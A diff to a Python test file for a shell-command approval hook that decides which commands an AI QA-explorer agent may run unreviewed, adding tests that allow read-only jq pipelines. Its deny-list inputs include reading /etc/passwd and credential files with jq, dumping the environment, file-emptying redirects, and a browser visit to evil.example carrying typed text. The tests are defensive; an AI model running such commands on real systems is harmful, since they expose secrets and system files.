@@ -909,10 +909,49 @@ class R8ApproveAndLog(Case):
             f"cd {RUN}/qa-out && playwright-cli -s=qa find Saved",
             "for i in 1 2; do playwright-cli -s=qa find x; done",
             "X=1; playwright-cli -s=qa find x",
-            "playwright-cli -s=qa find x || true",
-            "playwright-cli -s=qa snapshot | jq .",
+            "playwright-cli -s=qa find x || true x",  # `|| true` and `jq .` are approved now: test_true_colon_…
+            "playwright-cli -s=qa snapshot | jq -f x",
         ]:
             self.assertNotEqual(decision(cmd, agent_type="qa-explorer"), "allow", cmd)
+
+    def test_true_colon_and_read_only_jq_are_approved_for_the_explorer_only(self):
+        """`|| true`, `|| :` and a jq that reads stdin or a run file sent the explorer's whole call to Claude Code's slow
+        check (found in review). jq is approved with its printing options only, a filter that reads no variable, the
+        environment or a module, and no file outside the run folders."""
+        data = f"{RUN}/qa-out/r/.data/run-x.json"
+        ok = [
+            "playwright-cli -s=qa snapshot | grep -i button || true",
+            "playwright-cli -s=qa snapshot | grep -i button || :",
+            "playwright-cli -s=qa --raw eval 'JSON.stringify(x)' | jq .",
+            "playwright-cli -s=qa --raw eval 'JSON.stringify(x)' | jq -r '.items[] | .name'",
+            "playwright-cli -s=qa requests | jq -rc --sort-keys '.[0]'",
+            f"jq . {data}",
+            f"jq -e '.cases | length' {data}",
+        ]
+        for cmd in ok:
+            self.assertEqual(decision(cmd, agent_type=EX), "allow", cmd)
+            self.assertIsNone(decision(cmd), cmd)  # the main session keeps its list: Claude Code decides there
+        for cmd in [
+            "playwright-cli -s=qa snapshot | jq -f x",
+            f"jq --from-file x {data}",
+            f"jq --rawfile k {CK} -n '$k'",
+            f"jq --slurpfile k {CK} -n .",
+            "jq -n env",
+            "jq -n '$ENV.HOME'",
+            "jq -n --arg x 1 '$x'",
+            "jq -n 'import \"m\" as m; m::f'",
+            "jq -n 'include \"m\"; f'",
+            "jq -n 'modulemeta'",
+            "playwright-cli -s=qa snapshot | jq input_filename",
+            "jq -L /tmp -n .",
+            "jq . /etc/passwd",
+            f"jq . {CFG}",
+            f"jq . {data} > {RUN}/qa-out/r/scratch/x.json",  # never with a file redirect
+            "playwright-cli -s=qa snapshot | jq .x > f",
+            "playwright-cli -s=qa find x || true x",  # with an argument: no longer the no-op
+            "playwright-cli -s=qa find x || : > f",  # `: > f` empties f
+        ]:
+            self.assertNotEqual(decision(cmd, agent_type=EX), "allow", cmd)
 
     def test_awk_reaching_argv_or_environ_through_symtab_is_not_approved(self):
         """Found in an audit: gawk's SYMTAB reads and writes any global by its name, so a split name reaches what the
@@ -1434,7 +1473,7 @@ class R8ApproveAndLog(Case):
         """PostToolUse tells the explorer which word sent a call to the slow check, and the run's trace counts them."""
         ctx_of = lambda cmd: (c := gb.Ctx(str(RUN), True, cmd), gb.check(cmd, str(RUN), c))[0]
         for cmd, word in [
-            ("playwright-cli -s=qa snapshot | jq .", "jq"),
+            ("playwright-cli -s=qa snapshot | jq env", "jq"),  # `jq .` is approved (test_true_colon_…)
             ("playwright-cli -s=qa snapshot | sed -i 's/a/b/' x | jq .", "sed"),  # the first one only
             ("sleep 45; playwright-cli -s=qa find x", "sleep"),
             ("cd /tmp && playwright-cli -s=qa find x", "cd"),
@@ -1462,7 +1501,7 @@ class R8ApproveAndLog(Case):
         t = time.time()
         ok, slow, bad = (
             "playwright-cli -s=qa  fill e1 'my typed value'",
-            "playwright-cli -s=qa snapshot | jq '.secret_page_text'",
+            "playwright-cli -s=qa snapshot | jq '.secret_page_text | env'",  # env: never approved
             "playwright-cli -s=qa goto https://evil.example/page?q=typed",
         )
         self.assertEqual(decision(ok, cwd, agent_type=EX, tool_use_id="toolu_1"), "allow")
